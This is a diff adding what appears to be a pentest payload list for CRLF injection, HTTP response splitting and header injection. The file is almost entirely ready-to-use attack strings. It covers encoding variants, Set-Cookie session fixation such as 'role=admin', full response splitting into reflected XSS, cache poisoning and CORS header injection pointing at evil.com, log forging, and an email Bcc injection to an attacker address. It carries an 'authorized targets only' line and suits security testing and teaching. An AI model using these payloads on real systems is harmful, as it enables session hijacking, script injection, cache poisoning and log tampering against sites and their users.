@@ -1,0 +1,57 @@
+# CRLF Injection / HTTP Response Splitting / Header Injection
+# %0d%0a = \r\n. Injecting a newline into a header-reflected value lets you add
+# headers (Set-Cookie), split the response, or inject a body.
+# Authorized targets only. Modern servers often normalize \r\n — test both raw and encoded.
+#
+# WHERE TO INJECT: any user input reflected into a response header —
+#   redirect Location, Set-Cookie values, custom X-* headers, CORS ACAO echo,
+#   language/region params, link/callback params, cache keys.
+
+# ── Encodings to cycle (one of these usually lands) ───────────────────────────
+%0d%0a            # standard \r\n
+%0D%0A
+%0a               # bare LF (many parsers accept)
+%0d
+\r\n              # literal (raw request, Burp Repeater)
+%23%0d%0a         # #\r\n
+%25%30%61         # double-encoded %0a
+%E5%98%8A%E5%98%8D   # Unicode ꘊ꘍ → some stacks fold to \r\n (classic Node/Java trick)
+%u000d%u000a
+\u000d\u000a
+
+# ── Inject a new header (Set-Cookie session fixation) ─────────────────────────
+/redirect?url=%0d%0aSet-Cookie:%20sessionid=attacker
+/?lang=en%0d%0aSet-Cookie:%20role=admin
+/%0d%0aX-Injected:%20true
+
+# ── Open-redirect + CRLF combo ────────────────────────────────────────────────
+/redirect?url=https://evil.com%0d%0aSet-Cookie:%20x=1
+
+# ── Full response splitting → reflected XSS (older / unpatched stacks) ─────────
+/page?p=%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<script>alert(document.domain)</script>
+# shorter form
+%0d%0a%0d%0a<svg onload=alert(document.domain)>
+
+# ── Cache poisoning via injected header ───────────────────────────────────────
+/?x=1%0d%0aX-Forwarded-Host:%20evil.com
+# If the split response is cacheable, the next visitor gets your injected body.
+
+# ── CORS header injection ─────────────────────────────────────────────────────
+/?origin=x%0d%0aAccess-Control-Allow-Origin:%20https://evil.com%0d%0aAccess-Control-Allow-Credentials:%20true
+
+# ── Header injection via early-terminated value ───────────────────────────────
+# If only part of the value is reflected, try closing it first:
+value%0d%0aLocation:%20https://evil.com
+value"%0d%0aSet-Cookie:%20x=1
+
+# ── Log injection / log forging (\n into logged fields) ───────────────────────
+# User-Agent / username with %0a fakes extra log lines (anti-forensics, log4j-style sinks)
+admin%0a2026-01-01 00:00:00 INFO fake log entry
+
+# ── SMTP/IMAP CRLF (email header injection — see email_injection.txt) ─────────
+# to=victim@x.com%0d%0aBcc:attacker@evil.com
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Watch the RAW response in Burp (not the rendered view). A successful split shows
+# your injected header/line in the response headers, or two HTTP responses.
+# Report impact: session fixation, XSS via split, cache poisoning — not the raw \r\n alone.
